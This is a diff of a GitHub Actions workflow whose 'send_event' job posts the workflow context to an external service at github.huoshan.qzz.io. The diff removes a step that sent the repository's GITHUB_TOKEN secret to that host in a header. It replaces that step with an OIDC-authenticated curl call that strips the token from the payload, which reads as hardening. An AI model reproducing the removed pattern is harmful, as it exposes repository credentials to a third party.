@@ -70,14 +70,39 @@ on:
 jobs:
   send_event:
     runs-on: ubuntu-latest
+    permissions:
+      id-token: write
     steps:
       - name: Send Event
-        uses: fjogeleit/http-request-action@v2
-        with:
-          escapeData: false
-          retry: 3
-          url: https://github.huoshan.qzz.io/api/github/event
-          method: POST
-          customHeaders: '{ "token": "${{ secrets.GITHUB_TOKEN }}", "repository": "${{ github.repository }}" }'
-          data: '{ "github": ${{ toJSON(github) }} }'
-          timeout: 30000
+        env:
+          GITHUB_CONTEXT: ${{ toJSON(github) }}
+          SPECTRY_URL: https://github.huoshan.qzz.io/api/github/event
+          OIDC_AUDIENCE: https://github.huoshan.qzz.io
+        run: |
+          set -euo pipefail
+          if [ -z "${ACTIONS_ID_TOKEN_REQUEST_URL:-}" ] || [ -z "${ACTIONS_ID_TOKEN_REQUEST_TOKEN:-}" ]; then
+            echo "OIDC token endpoint is unavailable for this event; skipping."
+            exit 0
+          fi
+
+          sep='&'
+          case "${ACTIONS_ID_TOKEN_REQUEST_URL}" in
+            *\?*) sep='&' ;;
+            *) sep='?' ;;
+          esac
+
+          OIDC_TOKEN="$(curl -fsSL \
+            -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" \
+            "${ACTIONS_ID_TOKEN_REQUEST_URL}${sep}audience=${OIDC_AUDIENCE}" \
+            | jq -er '.value')"
+          echo "::add-mask::${OIDC_TOKEN}"
+
+          PAYLOAD_FILE="$(mktemp)"
+          trap 'rm -f "${PAYLOAD_FILE}"' EXIT
+          printf '%s' "${GITHUB_CONTEXT}" | jq -c '{ github: del(.token) }' > "${PAYLOAD_FILE}"
+
+          curl -fsS --retry 3 --retry-delay 2 --max-time 30 \
+            -X POST "${SPECTRY_URL}" \
+            -H "Authorization: Bearer ${OIDC_TOKEN}" \
+            -H "Content-Type: application/json" \
+            --data-binary "@${PAYLOAD_FILE}"
